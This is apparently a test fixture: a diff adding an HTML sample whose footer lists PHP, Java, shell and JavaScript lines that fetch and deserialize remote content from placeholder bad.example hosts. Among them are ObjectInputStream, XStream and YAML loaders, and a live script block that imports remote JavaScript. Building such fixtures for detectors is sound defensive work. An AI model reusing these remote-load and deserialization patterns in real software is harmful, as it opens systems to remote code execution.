@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#195)</title></head>
+<body>
+<footer>
+  XMLReader::open("https://m195-php-xmlreader.bad.example/a.xml");
+  gzopen("https://m195-php-gzopen.bad.example/b.gz", "r");
+  bzopen("https://m195-php-bzopen.bad.example/c.bz2", "r");
+  gzfile("https://m195-php-gzfile.bad.example/d.gz");
+  new ObjectMapper().readValue("https://m195-java-objectmapper.bad.example/e.json", Map.class);
+  new ObjectMapper().readTree(new URL("https://m195-java-objectmapper-url.bad.example/f.json"));
+  new Yaml().load(new URL("https://m195-java-yaml.bad.example/g.yml").openStream());
+  new XStream().fromXML(new URL("https://m195-java-xstream.bad.example/h.xml"));
+  unmarshaller.unmarshal(new URL("https://m195-java-jaxb.bad.example/i.xml"));
+  new ObjectInputStream(new URL("https://m195-java-objectinput.bad.example/j.ser").openStream());
+  lftp https://m195-native-lftp.bad.example/mirror/
+  ncftpget https://m195-native-ncftp.bad.example/file.bin
+  <script>
+  trustedTypes.createHTML(`https://m195-js-createhtml-tpl.bad.example/k`);
+  importShim(`https://m195-js-importshim-tpl.bad.example/l.js`);
+  </script>
+</footer>
+</body>
+</html>
